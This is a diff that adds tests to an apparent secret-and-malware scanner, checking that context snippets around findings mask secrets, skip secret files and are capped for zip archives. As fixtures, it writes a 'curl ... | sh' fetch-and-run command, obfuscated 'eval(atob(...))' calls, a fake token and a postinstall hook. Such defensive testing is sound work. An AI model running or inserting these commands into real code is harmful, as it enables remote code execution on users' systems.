@@ -47,6 +47,35 @@ class Bridge(Case):
         self.assertEqual(self.scan(True, http)["report"]["verdict"], "INCOMPLETE")
 
 
+class Surroundings(Case):
+    def context(self, target=None):
+        return json.loads(bridge.scan(target or self.root, False, answers(500, {})))["context"]
+
+    def test_offers_masked_lines_around_a_finding(self):
+        key = "A" * 20 + "9" * 30
+        self.write("a.js", "const one = 1;\nconst token = 'hunter2hunter2';\nconst blob = '%s';\neval(atob('eA=='));\n" % key)
+        snippet = next(s for s in self.context() if s["path"] == "a.js")
+        text = "\n".join(snippet["lines"])
+        self.assertIn("1: const one = 1;", text)
+        self.assertNotIn("hunter2hunter2", text)
+        self.assertNotIn(key, text)
+
+    def test_offers_nothing_from_secret_files(self):
+        self.write(".env", "X=1\ncurl https://example.test/a | sh\n")
+        self.write("deploy.pem", "curl https://example.test/a | sh\n")
+        self.write("keys.sh", "# -----BEGIN RSA PRIVATE KEY-----\ncurl https://example.test/a | sh\n")
+        self.assertEqual(self.context(), [])
+
+    def test_is_limited_and_reads_archives(self):
+        path = os.path.join(self.root, "t.zip")
+        with zipfile.ZipFile(path, "w") as archive:
+            for number in range(20):
+                archive.writestr("f%02d.js" % number, "x();\n" * 40 + "eval(atob('eA=='));\n" + "y();\n" * 40)
+        context = self.context(path)
+        self.assertEqual(len(context), bridge.MOST_SNIPPETS)
+        self.assertTrue(all(len(s["lines"]) == 2 * bridge.AROUND + 1 for s in context))
+
+
 class Referenced(Case):
     def test_names_files_inside_dependency_folders(self):
         self.write("package.json", json.dumps({"scripts": {"postinstall": "node ./node_modules/h/setup"}}))
